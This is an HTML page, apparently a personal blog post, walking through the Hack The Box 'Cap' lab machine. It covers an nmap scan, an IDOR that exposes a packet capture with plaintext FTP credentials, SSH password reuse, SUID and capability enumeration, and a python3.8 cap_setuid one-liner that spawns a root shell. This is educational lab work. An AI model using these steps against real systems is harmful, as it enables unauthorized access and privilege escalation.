@@ -1,0 +1,119 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta http-equiv="Content-Security-Policy" content="default-src 'none'; style-src 'self'; img-src 'self'; font-src 'self'; base-uri 'none'; form-action 'none'">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Cap | Notes from the lab</title>
+  <link rel="stylesheet" href="../../assets/style.css">
+</head>
+<body>
+  <header class="nav">
+    <a class="brand" href="../../index.html"><span class="brand-mark">◈</span> Hugo Nunes</a>
+  </header>
+  <article class="article">
+    <a class="back" href="../../labs.html">← Back to the side quests</a>
+    <h1>Cap</h1>
+    <div class="meta">
+      <span class="platform">HTB</span>
+      <span class="diff diff-easy">Easy</span>
+      <span class="tl-date">Linux</span>
+      
+      <span class="tl-date">29 December 2026</span>
+      
+    </div>
+    <blockquote>
+<p><strong>TL;DR:</strong> The dashboard lets you download a packet capture of each scan by id (/data/&lt;id&gt;). The id is an IDOR: /data/0 is an older capture that contains nathan's FTP credentials in plain text. SSH reuses the same password, which gives the user flag. For root, python3.8 has the cap_setuid capability (found with getcap), so setting uid 0 from python drops into a root shell.</p>
+</blockquote>
+<h2>Enumeration</h2>
+<pre><code># Nmap 7.993 scan initiated Tue Dec 29 12:49:42 2026 as: /usr/lib/nmap/nmap -sV -sC -T4 -o cap-nmap 10.129.8.214
+Nmap scan report for 10.129.8.214
+Host is up (0.037s latency).
+Not shown: 997 closed tcp ports (reset)
+PORT   STATE SERVICE VERSION
+21/tcp open  ftp     vsftpd 3.0.3
+22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.2 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey: 
+|   3072 fa:80:a9:b2:ca:3b:88:69:a4:28:9e:39:0d:27:d5:75 (RSA)
+|   256 96:d8:f8:e3:e8:f7:71:36:c5:49:d5:9d:b6:a4:c9:0c (ECDSA)
+|_  256 3f:d0:ff:91:eb:3b:f6:e1:9f:2e:8d:de:b3:de:b2:18 (ED25519)
+80/tcp open  http    Gunicorn
+|_http-title: Security Dashboard
+|_http-server-header: gunicorn
+Service Info: OSs: Unix, Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+# Nmap done at Tue Dec 29 12:49:55 2026 -- 1 IP address (1 host up) scanned in 13.40 seconds
+
+</code></pre>
+<p>We have an FTP. The script couldn't open it anonymously, so we could try, but it's a waste of time.</p>
+<p>Let's open the website on port 80:</p>
+<p><img alt="Pasted image 20261229170903" src="img/cap-pasted-image-20261229170903.png"></p>
+<p>This has a page that takes a security snapshot every 5 seconds, and we have a dynamic URL...</p>
+<p><img alt="Pasted image 20261229171018" src="img/cap-pasted-image-20261229171018.png"></p>
+<p>Found the packets at 6, 7, 8, but that was the connection from my machine...</p>
+<p>But 0 is not mine, because if we open it in Wireshark we find a connection to an FTP... and yeah, bingo, we have the credentials for the FTP:</p>
+<p>nathan:Buck3tH4TF0RM3!</p>
+<p>Let's check the FTP now:</p>
+<p><img alt="Pasted image 20261229172033" src="img/cap-pasted-image-20261229172033.png"></p>
+<p>we got the user flag</p>
+<h2>Foothold</h2>
+<p>We have the FTP user and password, let's try the same credentials on SSH:</p>
+<p><img alt="Pasted image 20261229172208" src="img/cap-pasted-image-20261229172208.png"></p>
+<p>Bingo!!!</p>
+<p>Now let's start with the first things I like to check, SUID and sudo permissions:</p>
+<pre><code>find / -perm -4000 -type f -ls 2&gt;/dev/null
+
+sudo -l
+id
+
+
+</code></pre>
+<p>Let's find what the nathan group has access to:</p>
+<pre><code>find / -group nathan 2&gt;/dev/null
+
+</code></pre>
+<p>I found an app.py with something interesting:</p>
+<pre><code>cat /var/www/html/app.py
+
+app = Flask(__name__)
+app.config['TEMPLATES_AUTO_RELOAD'] = True
+app.secret_key = b'&lt;redacted&gt;'
+limiter = Limiter(app, key_func=get_remote_address, default_limits=["99999999999999999 per day", "99999999999999999999 per hour"])
+pcapid = 0
+lock = False
+
+</code></pre>
+<h2>Privilege escalation</h2>
+<p>After the SUID and sudo checks, I looked at Linux capabilities:</p>
+<pre><code>getcap -r / 2&gt;/dev/null
+
+/usr/bin/python3.8 = cap_setuid,cap_net_bind_service+eip
+/usr/bin/ping = cap_net_raw+ep
+/usr/bin/traceroute6.iputils = cap_net_raw+ep
+/usr/bin/mtr-packet = cap_net_raw+ep
+/usr/lib/x86_64-linux-gnu/gstreamer1.0/gstreamer-1.0/gst-ptp-helper = cap_net_bind_service,cap_net_admin+ep
+</code></pre>
+<p>python3.8 stands out: it has cap_setuid (it also has cap_net_bind_service, but that one is not useful here). cap_setuid lets that one binary change its own user id, including to 0 (root), without being SUID root and without sudo. So we can run python, set our uid to 0, and spawn a shell, which gives us root.</p>
+<p>If we check the python entry on GTFOBins, in the capabilities section (https://gtfobins.org/gtfobins/python/#capabilities), we can abuse this and bingo, we have root access:</p>
+<pre><code>python3.8 -c 'import os; os.setuid(0); os.execl("/bin/sh", "sh")'
+# whoami
+root
+</code></pre>
+<pre><code>cd /root
+# ls
+root.txt  snap
+# cat root.txt
+
+</code></pre>
+<h2>Where I got stuck</h2>
+<p>When I started I noticed DHCP looked open and I spent a while wondering if that was the way in. It was not: the real entry point was the IDOR in the dashboard captures, so DHCP was just a detour.</p>
+<p>Then I wasted about 30 minutes on a python script, missing the simple thing: the site was dynamic and 0 is also a number, which was the IDOR all along.</p>
+<p>The second wall was root. I had the user flag and found app.py, but I was not sure it mattered. What I was missing was Linux capabilities: I did not know what getcap did, or that a capability on python could hand me root, so I needed a nudge before it clicked.</p>
+<h2>Lessons learned</h2>
+<ul>
+<li><strong>For me:</strong> trust your gut and go where it tells you, but double-check the simple, normal things before sinking time into a hard path. I went down a python-script dead end when the way in was right there: the site was dynamic, and 0 is also a number, which was the IDOR.</li>
+</ul>
+  </article>
+</body>
+</html>
